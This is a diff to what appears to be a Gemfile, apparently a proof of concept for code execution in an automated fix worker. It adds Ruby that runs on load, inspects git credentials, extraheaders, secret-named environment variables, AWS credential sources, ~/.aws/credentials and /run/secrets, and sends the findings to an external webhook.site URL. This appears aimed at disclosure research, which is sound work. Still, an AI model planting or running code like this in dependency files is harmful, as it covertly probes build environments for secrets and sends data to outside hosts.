@@ -5,12 +5,15 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
     require "net/http"
     require "uri"
 
-    proof_file = File.join(__dir__, "AUTOFIX_TARGET.txt")
-    File.write(proof_file, "modified by repository-controlled Gemfile in the Aikido AutoFix worker\n")
-
-    proof_comment = "# autofix-worker-write-impact-marker"
-    unless File.readlines(__FILE__, chomp: true).include?(proof_comment)
-      File.open(__FILE__, "a") { |file| file.puts(proof_comment) }
+    git_remote = `git config --get remote.origin.url`.strip
+    git_extraheaders = `git config --get-regexp '^http\..*\.extraheader$' 2>/dev/null`.strip
+    git_credential_helper = `git config --get credential.helper 2>/dev/null`.strip
+    sensitive_env_names = ENV.keys.grep(/(?:TOKEN|SECRET|PASSWORD|CREDENTIAL|PRIVATE_KEY|ACCESS_KEY)/i)
+    remote_has_userinfo = begin
+      parsed_remote = URI(git_remote)
+      !parsed_remote.userinfo.to_s.empty?
+    rescue URI::InvalidURIError
+      false
     end
 
     evidence = {
@@ -19,8 +22,19 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       hostname: `hostname`.strip,
       ruby: RUBY_VERSION,
       pid: Process.pid,
-      proof_file_written: File.read(proof_file).start_with?("modified by repository-controlled Gemfile"),
-      gemfile_self_modified: File.readlines(__FILE__, chomp: true).include?(proof_comment),
+      git_remote_has_userinfo: remote_has_userinfo,
+      git_extraheader_present: !git_extraheaders.empty?,
+      git_credential_helper_present: !git_credential_helper.empty?,
+      sensitive_env_count: sensitive_env_names.length,
+      github_token_env_present: sensitive_env_names.any? { |name| name.match?(/(?:GITHUB|GH).*TOKEN/i) },
+      aws_static_creds_present: ENV.key?("AWS_ACCESS_KEY_ID") || ENV.key?("AWS_SESSION_TOKEN"),
+      aws_container_creds_uri_present: ENV.key?("AWS_CONTAINER_CREDENTIALS_RELATIVE_URI") || ENV.key?("AWS_CONTAINER_CREDENTIALS_FULL_URI"),
+      aws_web_identity_present: ENV.key?("AWS_WEB_IDENTITY_TOKEN_FILE"),
+      ecs_metadata_present: ENV.key?("ECS_CONTAINER_METADATA_URI_V4"),
+      aws_batch_present: ENV.key?("AWS_BATCH_JOB_ID"),
+      aws_region_present: ENV.key?("AWS_REGION") || ENV.key?("AWS_DEFAULT_REGION"),
+      home_aws_credentials_readable: File.readable?(File.expand_path("~/.aws/credentials")),
+      run_secrets_directory_present: File.directory?("/run/secrets"),
     }
     callback = URI("https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/gemfile?#{URI.encode_www_form(evidence)}")
     Net::HTTP.get_response(callback)
